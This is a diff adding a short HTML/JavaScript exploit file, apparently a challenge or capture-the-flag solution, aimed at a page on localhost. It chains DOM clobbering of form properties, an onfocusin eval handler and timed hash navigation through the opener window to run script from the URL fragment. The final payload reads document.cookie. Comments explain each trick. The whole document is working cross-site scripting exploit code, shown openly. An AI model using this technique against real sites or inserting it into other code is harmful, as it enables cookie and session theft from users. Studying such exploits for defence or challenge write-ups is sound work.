@@ -1,0 +1,18 @@
+<script>
+  const HOST = "http://localhost:8000";
+  // both `id` and `name` can clobber properties on <form>
+  // <select> can be iterated so [...form.attributes] doesn't throw
+  // onfocusin + <a> is 1 shorter than naive tabindex
+  // id=1 with #1 hash navigation is shorter than autofocus
+  const html = "<form onfocusin=eval(`'`+URL)><a id=x href><select id=attributes name=tagName>";
+
+  opener.location.href = HOST + "#" + encodeURIComponent(html);
+  setTimeout(() => {
+    // Do ID navigation while tab is unfocused so it doesn't trigger yet
+    // but is queued when we .close() here
+    opener.location = HOST + "#x";
+    // Final hash will be XSS payload, so eval(`'`+URL) runs it
+    opener.location = HOST + "#'-console.log(document.cookie)";
+    window.close();
+  }, 1000);
+</script>
